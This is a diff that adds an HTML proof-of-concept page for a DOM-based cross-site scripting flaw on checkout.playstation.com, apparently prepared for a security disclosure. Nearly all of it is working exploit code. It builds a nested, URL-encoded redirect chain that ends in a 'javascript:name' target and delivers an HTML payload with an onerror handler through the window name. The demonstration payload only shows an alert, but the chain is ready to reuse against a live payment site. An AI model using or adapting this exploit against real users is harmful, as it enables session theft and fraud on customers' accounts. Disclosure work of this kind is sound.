@@ -1,0 +1,10 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>PoC: DOM XSS on checkout.playstation.com</title>
+<h1>PoC: DOM XSS on checkout.playstation.com</h1>
+<p>Security test page, for the researcher's own PlayStation test account only. It opens a checkout.playstation.com link in a new window. The window's name carries the script.</p>
+<button id=b style="font-size:24px">Open PlayStation checkout</button>
+<script>
+const url='https://checkout.playstation.com/post-purchase/order-lookup?clientId=eaf7500b-6f21-46ad-9da8-0bc76a389393&redirectUrl=https%3A%2F%2Fwww.playstation.com%2F&apmRedirectType=ADHOC_APM_PURCHASE&cart_uri=https%253A%252F%252Fcheckout.playstation.com%252Ferror%253FclientId%253D49e62e3e-7cbc-4637-8cc4-e929aaa4bc95%2526reason%253DaddApmFailed%2526redirectUrl%253Dhttps%25253A%25252F%25252Fcheckout.playstation.com%25252Fq7%2526hostUrl%253Dhttps%2525253A%2525252F%2525252Fcheckout.playstation.com%2525252Fapm-status%2525252Freverification-complete%2525253FclientId%2525253D90f5864b-b04a-4c40-a2cc-bb045b5f168f%25252526session%2525253Dverified%25252526paymentMethodId%2525253Dq7%25252526redirectUrl%2525253Dhttps%252525253A%252525252F%252525252Fcheckout.playstation.com%252525252Fq7%25252526hostUrl%2525253Djavascript%2525253Aname';
+const payload='<h1>XSS</h1><img src=q7 onerror=alert(document.domain)>';
+b.onclick=()=>window.open(url,payload);
+</script>
